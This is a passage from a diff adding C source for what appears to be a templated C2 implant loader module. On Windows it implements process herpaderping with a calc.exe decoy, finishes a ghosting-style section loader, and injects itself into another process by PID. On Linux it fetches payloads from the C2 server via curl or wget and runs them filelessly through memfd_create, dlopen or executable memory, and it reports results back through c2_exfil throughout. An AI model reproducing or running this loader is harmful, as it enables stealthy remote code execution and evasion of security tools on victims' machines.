+        GetCurrentProcess(), 0, hSection, NULL, NULL, 0);
+    CloseHandle(hSection);
+    if (status != 0 || !hProcess) return -1;
+
+    /* Write process parameters and create initial thread */
+    typedef struct {
+        ULONG_PTR Reserved1[2];
+        PVOID PebBaseAddress;
+    } PROCESS_BASIC_INFORMATION_G;
+
+    PROCESS_BASIC_INFORMATION_G pbi;
+    ULONG ret_len;
+    status = NtQueryInformationProcess(hProcess, 0 /* ProcessBasicInformation */,
+        &pbi, sizeof(pbi), &ret_len);
+    if (status != 0) { CloseHandle(hProcess); return -1; }
+
+    ULONG_PTR entry_rva = nt_hdr->OptionalHeader.AddressOfEntryPoint;
+    ULONG_PTR img_base;
+#ifdef _WIN64
+    ReadProcessMemory(hProcess, (PVOID)((ULONG_PTR)pbi.PebBaseAddress + 0x10),
+        &img_base, sizeof(img_base), NULL);
+#else
+    ReadProcessMemory(hProcess, (PVOID)((ULONG_PTR)pbi.PebBaseAddress + 0x08),
+        &img_base, sizeof(img_base), NULL);
+#endif
+
+    typedef NTSTATUS (NTAPI *pRtlCreateProcessParametersEx_t)(
+        PVOID *, PVOID, PVOID, PVOID, PVOID, PVOID, PVOID, PVOID, PVOID, PVOID, ULONG);
+    pRtlCreateProcessParametersEx_t RtlCreateProcessParametersEx =
+        (pRtlCreateProcessParametersEx_t)GetProcAddress(ntdll, "RtlCreateProcessParametersEx");
+
+    if (RtlCreateProcessParametersEx) {
+        UNICODE_STRING_G img_name;
+        wchar_t svchost_path[MAX_PATH];
+        GetSystemDirectoryW(svchost_path, MAX_PATH);
+        wcscat(svchost_path, L"\\svchost.exe");
+        RtlInitUnicodeString(&img_name, svchost_path);
+
+        PVOID params = NULL;
+        status = RtlCreateProcessParametersEx(&params, &img_name, NULL, NULL,
+            &img_name, NULL, NULL, NULL, NULL, NULL, 0x01 /* RTL_USER_PROC_PARAMS_NORMALIZED */);
+        if (status == 0 && params) {
+            PVOID remote_params = VirtualAllocEx(hProcess, params,
+                *(ULONG *)params /* Length field at offset 0 */,
+                MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+            if (!remote_params)
+                remote_params = VirtualAllocEx(hProcess, NULL,
+                    *(ULONG *)params, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+            if (remote_params) {
+                NtWriteVirtualMemory(hProcess, remote_params, params,
+                    *(ULONG *)params, NULL);
+#ifdef _WIN64
+                NtWriteVirtualMemory(hProcess,
+                    (PVOID)((ULONG_PTR)pbi.PebBaseAddress + 0x20),
+                    &remote_params, sizeof(remote_params), NULL);
+#else
+                NtWriteVirtualMemory(hProcess,
+                    (PVOID)((ULONG_PTR)pbi.PebBaseAddress + 0x10),
+                    &remote_params, sizeof(remote_params), NULL);
+#endif
+            }
+        }
+    }
+
+    HANDLE hThread = NULL;
+    status = NtCreateThreadEx(&hThread, THREAD_ALL_ACCESS, NULL, hProcess,
+        (PVOID)(img_base + entry_rva), NULL, 0, 0, 0, 0, NULL);
+    if (status != 0 || !hThread) { CloseHandle(hProcess); return -1; }
+
+    CloseHandle(hThread);
+    CloseHandle(hProcess);
+    return 0;
+}
+
+/* ── Process Herpaderping ── */
+
+static int loader_exec_herpaderp(const unsigned char *pe, int pe_size) {
+    if (pe_size < (int)sizeof(IMAGE_DOS_HEADER)) return -1;
+
+    IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)pe;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE) return -1;
+    IMAGE_NT_HEADERS *nt_hdr = (IMAGE_NT_HEADERS *)(pe + dos->e_lfanew);
+    if (nt_hdr->Signature != IMAGE_NT_SIGNATURE) return -1;
+
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNtCreateSection_t NtCreateSection = (pNtCreateSection_t)GetProcAddress(ntdll, "NtCreateSection");
+    pNtCreateProcessEx_t NtCreateProcessEx = (pNtCreateProcessEx_t)GetProcAddress(ntdll, "NtCreateProcessEx");
+    pNtQueryInformationProcess_t NtQueryInformationProcess = (pNtQueryInformationProcess_t)GetProcAddress(ntdll, "NtQueryInformationProcess");
+    pNtWriteVirtualMemory_t NtWriteVirtualMemory = (pNtWriteVirtualMemory_t)GetProcAddress(ntdll, "NtWriteVirtualMemory");
+    pNtCreateThreadEx_t NtCreateThreadEx = (pNtCreateThreadEx_t)GetProcAddress(ntdll, "NtCreateThreadEx");
+    pRtlInitUnicodeString_t RtlInitUnicodeString = (pRtlInitUnicodeString_t)GetProcAddress(ntdll, "RtlInitUnicodeString");
+
+    if (!NtCreateSection || !NtCreateProcessEx || !NtQueryInformationProcess ||
+        !NtWriteVirtualMemory || !NtCreateThreadEx)
+        return -1;
+
+    char tmp_path[MAX_PATH];
+    GetTempPathA(MAX_PATH, tmp_path);
+    char tmp_file[MAX_PATH];
+    snprintf(tmp_file, MAX_PATH, "%s%08lx.exe", tmp_path, GetTickCount());
+
+    HANDLE hFile = CreateFileA(tmp_file, GENERIC_READ | GENERIC_WRITE,
+        FILE_SHARE_READ, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hFile == INVALID_HANDLE_VALUE) return -1;
+
+    DWORD written;
+    WriteFile(hFile, pe, pe_size, &written, NULL);
+    FlushFileBuffers(hFile);
+
+    HANDLE hSection = NULL;
+    NTSTATUS status = NtCreateSection(&hSection, SECTION_ALL_ACCESS, NULL, NULL,
+        PAGE_READONLY, SEC_IMAGE, hFile);
+    if (status != 0 || !hSection) { CloseHandle(hFile); DeleteFileA(tmp_file); return -1; }
+
+    HANDLE hProcess = NULL;
+    status = NtCreateProcessEx(&hProcess, PROCESS_ALL_ACCESS, NULL,
+        GetCurrentProcess(), 0, hSection, NULL, NULL, 0);
+    CloseHandle(hSection);
+    if (status != 0 || !hProcess) { CloseHandle(hFile); DeleteFileA(tmp_file); return -1; }
+
+    /* Overwrite the file on disk with a decoy (calc.exe) */
+    SetFilePointer(hFile, 0, NULL, FILE_BEGIN);
+    char decoy_path[MAX_PATH];
+    GetSystemDirectoryA(decoy_path, MAX_PATH);
+    strcat(decoy_path, "\\calc.exe");
+    HANDLE hDecoy = CreateFileA(decoy_path, GENERIC_READ, FILE_SHARE_READ,
+        NULL, OPEN_EXISTING, 0, NULL);
+    if (hDecoy != INVALID_HANDLE_VALUE) {
+        unsigned char buf[4096];
+        DWORD rd;
+        SetFilePointer(hFile, 0, NULL, FILE_BEGIN);
+        while (ReadFile(hDecoy, buf, sizeof(buf), &rd, NULL) && rd > 0) {
+            WriteFile(hFile, buf, rd, &written, NULL);
+        }
+        SetEndOfFile(hFile);
+        CloseHandle(hDecoy);
+    }
+    FlushFileBuffers(hFile);
+    CloseHandle(hFile);
+
+    typedef struct {
+        ULONG_PTR Reserved1[2];
+        PVOID PebBaseAddress;
+    } PROCESS_BASIC_INFORMATION_H;
+
+    PROCESS_BASIC_INFORMATION_H pbi;
+    ULONG ret_len;
+    status = NtQueryInformationProcess(hProcess, 0, &pbi, sizeof(pbi), &ret_len);
+    if (status != 0) { CloseHandle(hProcess); DeleteFileA(tmp_file); return -1; }
+
+    ULONG_PTR entry_rva = nt_hdr->OptionalHeader.AddressOfEntryPoint;
+    ULONG_PTR img_base;
+#ifdef _WIN64
+    ReadProcessMemory(hProcess, (PVOID)((ULONG_PTR)pbi.PebBaseAddress + 0x10),
+        &img_base, sizeof(img_base), NULL);
+#else
+    ReadProcessMemory(hProcess, (PVOID)((ULONG_PTR)pbi.PebBaseAddress + 0x08),
+        &img_base, sizeof(img_base), NULL);
+#endif
+
+    typedef NTSTATUS (NTAPI *pRtlCreateProcessParametersEx_t)(
+        PVOID *, PVOID, PVOID, PVOID, PVOID, PVOID, PVOID, PVOID, PVOID, PVOID, ULONG);
+    pRtlCreateProcessParametersEx_t RtlCreateProcessParametersEx =
+        (pRtlCreateProcessParametersEx_t)GetProcAddress(ntdll, "RtlCreateProcessParametersEx");
+
+    if (RtlCreateProcessParametersEx) {
+        UNICODE_STRING_G img_name;
+        wchar_t wpath[MAX_PATH];
+        MultiByteToWideChar(CP_ACP, 0, tmp_file, -1, wpath, MAX_PATH);
+        wchar_t nt_path[MAX_PATH + 4];
+        swprintf(nt_path, MAX_PATH + 4, L"\\??\\%s", wpath);
+        RtlInitUnicodeString(&img_name, nt_path);
+
+        PVOID params = NULL;
+        status = RtlCreateProcessParametersEx(&params, &img_name, NULL, NULL,
+            &img_name, NULL, NULL, NULL, NULL, NULL, 0x01);
+        if (status == 0 && params) {
+            PVOID remote_params = VirtualAllocEx(hProcess, params,
+                *(ULONG *)params, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+            if (!remote_params)
+                remote_params = VirtualAllocEx(hProcess, NULL,
+                    *(ULONG *)params, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+            if (remote_params) {
+                NtWriteVirtualMemory(hProcess, remote_params, params,
+                    *(ULONG *)params, NULL);
+#ifdef _WIN64
+                NtWriteVirtualMemory(hProcess,
+                    (PVOID)((ULONG_PTR)pbi.PebBaseAddress + 0x20),
+                    &remote_params, sizeof(remote_params), NULL);
+#else
+                NtWriteVirtualMemory(hProcess,
+                    (PVOID)((ULONG_PTR)pbi.PebBaseAddress + 0x10),
+                    &remote_params, sizeof(remote_params), NULL);
+#endif
+            }
+        }
+    }
+
+    HANDLE hThread = NULL;
+    status = NtCreateThreadEx(&hThread, THREAD_ALL_ACCESS, NULL, hProcess,
+        (PVOID)(img_base + entry_rva), NULL, 0, 0, 0, 0, NULL);
+    if (status != 0 || !hThread) { CloseHandle(hProcess); DeleteFileA(tmp_file); return -1; }
+
+    CloseHandle(hThread);
+    CloseHandle(hProcess);
+    return 0;
+}
+
+/* ── Gap 70: Process Migration ── */
+
+static unsigned char _migrate_key[] = {{ config.transport_key }};
+
+static DWORD _find_pid_by_name(const char *name) {
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE) return 0;
+    PROCESSENTRY32 pe = { .dwSize = sizeof(pe) };
+    DWORD pid = 0;
+    if (Process32First(snap, &pe)) {
+        do {
+            if (_stricmp(pe.szExeFile, name) == 0) {
+                pid = pe.th32ProcessID;
+                break;
+            }
+        } while (Process32Next(snap, &pe));
+    }
+    CloseHandle(snap);
+    return pid;
+}
+
+typedef NTSTATUS (NTAPI *fn_NtCreateThreadEx2)(
+    PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID,
+    ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+
+static int loader_migrate(DWORD target_pid, const char *host, int port) {
+    char msg[256];
+
+    HANDLE hProc = OpenProcess(PROCESS_ALL_ACCESS, FALSE, target_pid);
+    if (!hProc) {
+        int n = snprintf(msg, sizeof(msg),
+            "[!] Cannot open PID %lu (0x%lx)\n", target_pid, GetLastError());
+        c2_exfil("MIGRATE", msg, n);
+        return -1;
+    }
+
+    char self_path[MAX_PATH];
+    GetModuleFileNameA(NULL, self_path, MAX_PATH);
+    HANDLE hSelf = CreateFileA(self_path, GENERIC_READ, FILE_SHARE_READ,
+                                NULL, OPEN_EXISTING, 0, NULL);
+    if (hSelf == INVALID_HANDLE_VALUE) {
+        CloseHandle(hProc);
+        c2_exfil("MIGRATE", "[!] Cannot read own PE\n", 23);
+        return -1;
+    }
+    DWORD pe_sz = GetFileSize(hSelf, NULL);
+    unsigned char *pe_data = (unsigned char *)malloc(pe_sz);
+    if (!pe_data) { CloseHandle(hSelf); CloseHandle(hProc); return -1; }
+    DWORD rd;
+    ReadFile(hSelf, pe_data, pe_sz, &rd, NULL);
+    CloseHandle(hSelf);
+
+    ipc_pipe_t pipe;
+    ipc_pipe_opts opts = IPC_PIPE_OPTS_DEFAULT;
+    opts.xor_encrypt = 1;
+    memcpy(opts.xor_key, _migrate_key, 16);
+    opts.xor_key_len = 16;
+
+    char pipe_name[128];
+    ipc_pipe_gen_name(pipe_name, sizeof(pipe_name));
+
+    if (ipc_pipe_create(&pipe, pipe_name, &opts) != 0) {
+        free(pe_data);
+        CloseHandle(hProc);
+        c2_exfil("MIGRATE", "[!] Pipe create failed\n", 23);
+        return -1;
+    }
+
+    IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)pe_data;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE) {
+        free(pe_data); CloseHandle(hProc); ipc_pipe_close(&pipe);
+        return -1;
+    }
+    IMAGE_NT_HEADERS *nt = (IMAGE_NT_HEADERS *)(pe_data + dos->e_lfanew);
+    DWORD img_sz = nt->OptionalHeader.SizeOfImage;
+
+    LPVOID remote_base = VirtualAllocEx(hProc, NULL, img_sz,
+        MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+    if (!remote_base) {
+        free(pe_data); CloseHandle(hProc); ipc_pipe_close(&pipe);
+        c2_exfil("MIGRATE", "[!] VirtualAllocEx failed\n", 26);
+        return -1;
+    }
+
+    SIZE_T written;
+    WriteProcessMemory(hProc, remote_base, pe_data,
+                       nt->OptionalHeader.SizeOfHeaders, &written);
+
+    IMAGE_SECTION_HEADER *sec = IMAGE_FIRST_SECTION(nt);
+    for (WORD i = 0; i < nt->FileHeader.NumberOfSections; i++) {
+        if (sec[i].SizeOfRawData > 0) {
+            WriteProcessMemory(hProc,
+                (BYTE *)remote_base + sec[i].VirtualAddress,
+                pe_data + sec[i].PointerToRawData,
+                sec[i].SizeOfRawData, &written);
+        }
+    }
+
+    /* write pipe name into a small region the stub can find */
+    LPVOID remote_pipe = VirtualAllocEx(hProc, NULL, 256,
+        MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (remote_pipe) {
+        WriteProcessMemory(hProc, remote_pipe, pipe_name,
+                           strlen(pipe_name) + 1, &written);
+    }
+
+    DWORD entry_rva = nt->OptionalHeader.AddressOfEntryPoint;
+    fn_NtCreateThreadEx2 pNtCTE = (fn_NtCreateThreadEx2)
+        GetProcAddress(GetModuleHandleA("ntdll.dll"), "NtCreateThreadEx");
+
+    HANDLE hThread = NULL;
+    if (pNtCTE) {
+        pNtCTE(&hThread, THREAD_ALL_ACCESS, NULL, hProc,
+               (PVOID)((BYTE *)remote_base + entry_rva), remote_pipe,
+               0, 0, 0, 0, NULL);
+    }
+    if (!hThread) {
+        hThread = CreateRemoteThread(hProc, NULL, 0,
+            (LPTHREAD_START_ROUTINE)((BYTE *)remote_base + entry_rva),
+            remote_pipe, 0, NULL);
+    }
+
+    free(pe_data);
+
+    if (!hThread) {
+        VirtualFreeEx(hProc, remote_base, 0, MEM_RELEASE);
+        if (remote_pipe) VirtualFreeEx(hProc, remote_pipe, 0, MEM_RELEASE);
+        CloseHandle(hProc);
+        ipc_pipe_close(&pipe);
+        c2_exfil("MIGRATE", "[!] Remote thread creation failed\n", 35);
+        return -1;
+    }
+    CloseHandle(hThread);
+    CloseHandle(hProc);
+
+    /* wait for migrated copy to connect back via pipe */
+    if (ipc_pipe_accept(&pipe) != 0) {
+        ipc_pipe_close(&pipe);
+        c2_exfil("MIGRATE", "[!] Pipe accept timeout\n", 24);
+        return -1;
+    }
+
+    /* transfer session state: host, port, transport key */
+    char state[1024];
+    int slen = snprintf(state, sizeof(state), "%s:%d", host, port);
+    ipc_pipe_write(&pipe, state, slen + 1, &opts);
+
+    unsigned char ack[4];
+    ipc_pipe_read(&pipe, ack, sizeof(ack), &opts);
+    ipc_pipe_close(&pipe);
+
+    int n = snprintf(msg, sizeof(msg),
+        "[+] Migrated to PID %lu successfully\n", target_pid);
+    c2_exfil("MIGRATE", msg, n);
+    return 0;
+}
+
+/* ── Trigger: parse load:<type>:<id>[|<args>] ── */
+
+void mod_loader_trigger(const char *host, int port) {
+    const char *arg = c2_cmd_get_arg();
+    if (!arg || !arg[0]) {
+        c2_exfil("BOF_OUTPUT", "[!] No loader arguments\n", 24);
+        return;
+    }
+
+    /* parse type */
+    const char *colon = strchr(arg, ':');
+    if (!colon) {
+        c2_exfil("BOF_OUTPUT", "[!] Invalid load format\n", 24);
+        return;
+    }
+
+    char type[16] = {0};
+    int tlen = (int)(colon - arg);
+    if (tlen <= 0 || tlen >= (int)sizeof(type)) {
+        c2_exfil("BOF_OUTPUT", "[!] Invalid load type\n", 22);
+        return;
+    }
+    memcpy(type, arg, tlen);
+
+    /* parse id and args */
+    const char *rest = colon + 1;
+    const char *sep = strchr(rest, '|');
+    char loader_id[64] = {0};
+    int id_len = sep ? (int)(sep - rest) : (int)strlen(rest);
+    if (id_len <= 0 || id_len >= (int)sizeof(loader_id)) {
+        c2_exfil("BOF_OUTPUT", "[!] Invalid loader ID\n", 22);
+        return;
+    }
+    memcpy(loader_id, rest, id_len);
+
+    const char *user_args = sep ? sep + 1 : NULL;
+    int user_args_len = user_args ? (int)strlen(user_args) : 0;
+
+{% if config.transport == "http" %}
+    int dl_port = port;
+{% else %}
+    int dl_port = {{ config.get('http_port', 443) }};
+{% endif %}
+
+    int data_size = 0;
+    unsigned char *data = loader_download(host, dl_port, loader_id, &data_size);
+    if (!data || data_size < 4) {
+        c2_exfil("BOF_OUTPUT", "[!] Failed to download payload\n", 31);
+        if (data) free(data);
+        return;
+    }
+
+    int rc = -1;
+    char msg[256];
+
+    if (strcmp(type, "bof") == 0) {
+        rc = mod_bof_exec(data, data_size,
+                          (const unsigned char *)user_args, user_args_len,
+                          host, port);
+    } else if (strcmp(type, "pe") == 0) {
+        rc = loader_exec_pe(data, data_size);
+        if (rc == 0) {
+            int n = snprintf(msg, sizeof(msg),
+                "[+] PE loaded (%d bytes)\n", data_size);
+            c2_exfil("BOF_OUTPUT", msg, n);
+        }
+    } else if (strcmp(type, "shellcode") == 0) {
+        rc = loader_exec_shellcode(data, data_size);
+        if (rc == 0) {
+            int n = snprintf(msg, sizeof(msg),
+                "[+] Shellcode executed (%d bytes)\n", data_size);
+            c2_exfil("BOF_OUTPUT", msg, n);
+        }
+    } else if (strcmp(type, "dotnet") == 0) {
+        rc = loader_exec_dotnet(data, data_size, user_args);
+        if (rc == 0) {
+            int n = snprintf(msg, sizeof(msg),
+                "[+] .NET assembly executed (%d bytes)\n", data_size);
+            c2_exfil("BOF_OUTPUT", msg, n);
+        }
+    } else if (strcmp(type, "ghost") == 0) {
+        rc = loader_exec_ghost(data, data_size);
+        if (rc == 0) {
+            int n = snprintf(msg, sizeof(msg),
+                "[+] Process ghosting executed (%d bytes)\n", data_size);
+            c2_exfil("BOF_OUTPUT", msg, n);
+        }
+    } else if (strcmp(type, "herp") == 0) {
+        rc = loader_exec_herpaderp(data, data_size);
+        if (rc == 0) {
+            int n = snprintf(msg, sizeof(msg),
+                "[+] Process herpaderping executed (%d bytes)\n", data_size);
+            c2_exfil("BOF_OUTPUT", msg, n);
+        }
+    } else if (strcmp(type, "migrate") == 0) {
+        DWORD pid = (DWORD)atoi(loader_id);
+        if (pid == 0) pid = _find_pid_by_name(loader_id);
+        if (pid == 0) {
+            int n = snprintf(msg, sizeof(msg),
+                "[!] Cannot find process: %s\n", loader_id);
+            c2_exfil("BOF_OUTPUT", msg, n);
+        } else {
+            rc = loader_migrate(pid, host, port);
+        }
+        free(data);
+        return;
+    } else {
+        int n = snprintf(msg, sizeof(msg),
+            "[!] Unknown loader type: %s\n", type);
+        c2_exfil("BOF_OUTPUT", msg, n);
+    }
+
+    if (rc != 0 && strcmp(type, "bof") != 0) {
+        int n = snprintf(msg, sizeof(msg),
+            "[!] Loader '%s' failed (rc=%d)\n", type, rc);
+        c2_exfil("BOF_OUTPUT", msg, n);
+    }
+
+    memset(data, 0, data_size);
+    free(data);
+}
+
+#else   /* !_WIN32 — Linux fileless loader */
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <unistd.h>
+#include <dlfcn.h>
+#include <sys/mman.h>
+#include <sys/syscall.h>
+#include <sys/types.h>
+#include <sys/wait.h>
+#include <sys/socket.h>
+#include <sys/time.h>
+#include <netdb.h>
+#include "c2_exfil.h"
+#include "c2_cmd.h"
+
+/* Native HTTP GET for plain http:// — zero external deps */
+static unsigned char *_ldr_native_get(const char *url, const char *auth_token,
+                                      int *out_size) {
+    *out_size = 0;
+    if (strncmp(url, "http://", 7) != 0) return NULL;
+    const char *p = url + 7;
+    char host[256]; int port = 80;
+    const char *sl = strchr(p, '/');
+    const char *co = strchr(p, ':');
+    int hlen;
+    if (co && (!sl || co < sl)) { hlen=(int)(co-p); port=atoi(co+1); }
+    else if (sl) { hlen=(int)(sl-p); }
+    else { hlen=(int)strlen(p); }
+    if (hlen >= 256) return NULL;
+    memcpy(host, p, hlen); host[hlen] = '\0';
+    const char *path = sl ? sl : "/";
+
+    struct addrinfo hints={0}, *res=NULL;
+    hints.ai_family=AF_UNSPEC; hints.ai_socktype=SOCK_STREAM;
+    char ps[8]; snprintf(ps,sizeof(ps),"%d",port);
+    if (getaddrinfo(host,ps,&hints,&res)!=0||!res) return NULL;
+    int s=socket(res->ai_family,SOCK_STREAM,res->ai_protocol);
+    if (s>=0) {
+        struct timeval tv={30,0};
+        setsockopt(s,SOL_SOCKET,SO_RCVTIMEO,&tv,sizeof(tv));
+        setsockopt(s,SOL_SOCKET,SO_SNDTIMEO,&tv,sizeof(tv));
+        if (connect(s,res->ai_addr,res->ai_addrlen)!=0) { close(s); s=-1; }
+    }
+    freeaddrinfo(res);
+    if (s<0) return NULL;
+
+    char hdr[1024]; int hlen2;
+    if (auth_token && auth_token[0])
+        hlen2=snprintf(hdr,sizeof(hdr),
+            "GET %s HTTP/1.1\r\nHost: %s\r\nConnection: close\r\n"
+            "User-Agent: Mozilla/5.0\r\nX-Grevikt-Build: %s\r\n\r\n",
+            path, host, auth_token);
+    else
+        hlen2=snprintf(hdr,sizeof(hdr),
+            "GET %s HTTP/1.1\r\nHost: %s\r\nConnection: close\r\n"
+            "User-Agent: Mozilla/5.0\r\n\r\n", path, host);
+    send(s, hdr, hlen2, 0);
+
+    int cap=512*1024, rlen=0;
+    unsigned char *rbuf=(unsigned char*)malloc(cap);
+    if (!rbuf) { close(s); return NULL; }
+    while (1) {
+        if (rlen+4096>=cap) {
+            if (cap>32*1024*1024) break;
+            unsigned char *nb=(unsigned char*)realloc(rbuf,cap*2);
+            if (!nb) break; rbuf=nb; cap*=2;
+        }
+        int n=(int)recv(s,(char*)rbuf+rlen,cap-rlen-1,0); if(n<=0)break; rlen+=n;
+    }
+    close(s);
+    if (!rlen) { free(rbuf); return NULL; }
+    rbuf[rlen]='\0';
+    char *split=strstr((char*)rbuf,"\r\n\r\n");
+    if (!split) { free(rbuf); return NULL; }
+    int body_off=(int)(split+4-(char*)rbuf);
+    int body_len=rlen-body_off;
+    if (body_len<=0) { free(rbuf); return NULL; }
+    unsigned char *result=(unsigned char*)malloc(body_len);
+    if (!result) { free(rbuf); return NULL; }
+    memcpy(result, rbuf+body_off, body_len);
+    free(rbuf); *out_size=body_len;
+    return result;
+}
+
+static unsigned char *ldr_download(const char *host, int port,
+                                   const char *loader_id, int *out_size) {
+    *out_size = 0;
+    char url[512];
+    snprintf(url, sizeof(url), "https://%s:%d/api/loader/fetch/%s",
+             host, port, loader_id);
+
+    char cmd[1024];
+    snprintf(cmd, sizeof(cmd),
+        "curl -sk -H 'X-Grevikt-Build: {{ config.http_auth_token | default('') }}' '%s' 2>/dev/null",
+        url);
+    FILE *fp = popen(cmd, "r");
+    if (!fp) {
+        snprintf(cmd, sizeof(cmd),
+            "wget -q --no-check-certificate "
+            "--header='X-Grevikt-Build: {{ config.http_auth_token | default('') }}' "
+            "-O - '%s' 2>/dev/null", url);
+        fp = popen(cmd, "r");
+    }
+
+    unsigned char *buf = NULL;
+    int total = 0;
+
+    if (fp) {
+        int cap = 256 * 1024;
+        buf = (unsigned char *)malloc(cap);
+        if (!buf) { pclose(fp); goto native_fallback; }
+        while (1) {
+            int n = (int)fread(buf + total, 1, cap - total, fp);
+            if (n <= 0) break;
+            total += n;
+            if (total + 4096 >= cap) {
+                cap *= 2;
+                if (cap > 32 * 1024 * 1024) break;
+                unsigned char *nb = (unsigned char *)realloc(buf, cap);
+                if (!nb) { free(buf); buf = NULL; break; }
+                buf = nb;
+            }
+        }
+        pclose(fp);
+        if (!buf || total == 0) { free(buf); buf = NULL; goto native_fallback; }
+        goto done;
+    }
+
+native_fallback:;
+    /* Try plain HTTP if the server happens to be http:// (dev/internal) */
+    {
+        char http_url[512];
+        snprintf(http_url, sizeof(http_url), "http://%s:%d/api/loader/fetch/%s",
+                 host, port, loader_id);
+        buf = _ldr_native_get(http_url, "{{ config.http_auth_token | default('') }}", &total);
+        if (!buf) return NULL;
+    }
+
+done:;
+    int dec_len = 0;
+    unsigned char *dec = seal_decrypt(buf, total, &dec_len);
+    if (dec) { free(buf); *out_size = dec_len; return dec; }
+    *out_size = total;
+    return buf;
+}
+
+/* ELF: fork + memfd_create + fexecve — no disk touch */
+static int ldr_exec_elf(const unsigned char *data, int size,
+                        const char *user_args) {
+    int fd = (int)syscall(SYS_memfd_create, "", 1);
+    if (fd < 0) return -1;
+    int w = 0;
+    while (w < size) {
+        int n = (int)write(fd, data + w, size - w);
+        if (n <= 0) { close(fd); return -1; }
+        w += n;
+    }
+    char fdpath[64];
+    snprintf(fdpath, sizeof(fdpath), "/proc/self/fd/%d", fd);
+
+    char *argv_buf = NULL;
+    char *argv[64];
+    argv[0] = fdpath;
+    int argc = 1;
+    if (user_args && *user_args) {
+        argv_buf = strdup(user_args);
+        char *saveptr;
+        char *tok = strtok_r(argv_buf, " ", &saveptr);
+        while (tok && argc < 63) {
+            argv[argc++] = tok;
+            tok = strtok_r(NULL, " ", &saveptr);
+        }
+    }
+    argv[argc] = NULL;
+
+    extern char **environ;
+    pid_t pid = fork();
+    if (pid == 0) {
+        setsid();
+        fexecve(fd, argv, environ);
+        execv(fdpath, argv);
+        _exit(127);
+    }
+    close(fd);
+    if (argv_buf) free(argv_buf);
+    return pid > 0 ? 0 : -1;
+}
+
+/* .so: memfd_create + dlopen /proc/self/fd/N, call module_init if present */
+static int ldr_load_so(const unsigned char *data, int size) {
+    int fd = (int)syscall(SYS_memfd_create, "", 1);
+    if (fd < 0) return -1;
+    int w = 0;
+    while (w < size) {
+        int n = (int)write(fd, data + w, size - w);
+        if (n <= 0) { close(fd); return -1; }
+        w += n;
+    }
+    char fdpath[64];
+    snprintf(fdpath, sizeof(fdpath), "/proc/self/fd/%d", fd);
+    void *hdl = dlopen(fdpath, RTLD_NOW | RTLD_GLOBAL);
+    close(fd);
+    if (!hdl) return -1;
+    void (*entry)(void) = (void (*)(void))dlsym(hdl, "module_init");
+    if (!entry) entry = (void (*)(void))dlsym(hdl, "_start_module");
+    if (entry) entry();
+    return 0;
+}
+
+/* shellcode: anon mmap(PROT_EXEC) + fork + call */
+static int ldr_exec_shellcode(const unsigned char *data, int size) {
+    void *mem = mmap(NULL, (size_t)size,
+                     PROT_READ | PROT_WRITE | PROT_EXEC,
+                     MAP_ANON | MAP_PRIVATE, -1, 0);
+    if (mem == MAP_FAILED) return -1;
+    memcpy(mem, data, (size_t)size);
+    pid_t pid = fork();
+    if (pid == 0) {
+        setsid();
+        ((void (*)(void))mem)();
+        _exit(0);
+    }
+    munmap(mem, (size_t)size);
+    return pid > 0 ? 0 : -1;
+}
+
+void mod_loader_trigger(const char *host, int port) {
+    const char *arg = c2_cmd_get_arg();
+    if (!arg || !arg[0]) {
+        c2_exfil("LOAD_OUT", "[!] No loader arguments\n", 24);
+        return;
+    }
+
+    const char *colon = strchr(arg, ':');
+    if (!colon) {
+        c2_exfil("LOAD_OUT", "[!] Invalid load format\n", 24);
+        return;
+    }
+    char type[16] = {0};
+    int tlen = (int)(colon - arg);
+    if (tlen <= 0 || tlen >= (int)sizeof(type)) {
+        c2_exfil("LOAD_OUT", "[!] Invalid load type\n", 22);
+        return;
+    }
+    memcpy(type, arg, tlen);
+
+    const char *rest = colon + 1;
+    const char *pipe_sep = strchr(rest, '|');
+    char loader_id[64] = {0};
+    int id_len = pipe_sep ? (int)(pipe_sep - rest) : (int)strlen(rest);
+    if (id_len <= 0 || id_len >= (int)sizeof(loader_id)) {
+        c2_exfil("LOAD_OUT", "[!] Invalid loader ID\n", 22);
+        return;
+    }
+    memcpy(loader_id, rest, id_len);
+    const char *user_args = pipe_sep ? pipe_sep + 1 : NULL;
+
+{% if config.transport == "http" %}
+    int dl_port = port;
+{% else %}
+    int dl_port = {{ config.get('http_port', 443) }};
+{% endif %}
+
+    int data_size = 0;
+    unsigned char *data = ldr_download(host, dl_port, loader_id, &data_size);
+    if (!data || data_size < 4) {
+        c2_exfil("LOAD_OUT", "[!] Download failed\n", 20);
+        if (data) free(data);
+        return;
+    }
+
+    int rc = -1;
+    char msg[256];
+
+    if (strcmp(type, "elf") == 0) {
+        rc = ldr_exec_elf(data, data_size, user_args);
+        if (rc == 0) {
+            int n = snprintf(msg, sizeof(msg),
+                "[+] ELF launched (%d bytes)\n", data_size);
+            c2_exfil("LOAD_OUT", msg, n);
+        }
+    } else if (strcmp(type, "so") == 0) {
+        rc = ldr_load_so(data, data_size);
+        if (rc == 0) {
+            int n = snprintf(msg, sizeof(msg),
+                "[+] .so launched (%d bytes)\n", data_size);
+            c2_exfil("LOAD_OUT", msg, n);
+        }
+    } else if (strcmp(type, "shellcode") == 0) {
+        rc = ldr_exec_shellcode(data, data_size);
+        if (rc == 0) {
+            int n = snprintf(msg, sizeof(msg),
+                "[+] Shellcode executed (%d bytes)\n", data_size);
+            c2_exfil("LOAD_OUT", msg, n);
+        }
+    } else {
+        int n = snprintf(msg, sizeof(msg),
+            "[!] Unknown type for Linux: %s\n", type);
+        c2_exfil("LOAD_OUT", msg, n);
+        memset(data, 0, data_size);
+        free(data);
+        return;
+    }
+
+    if (rc != 0) {
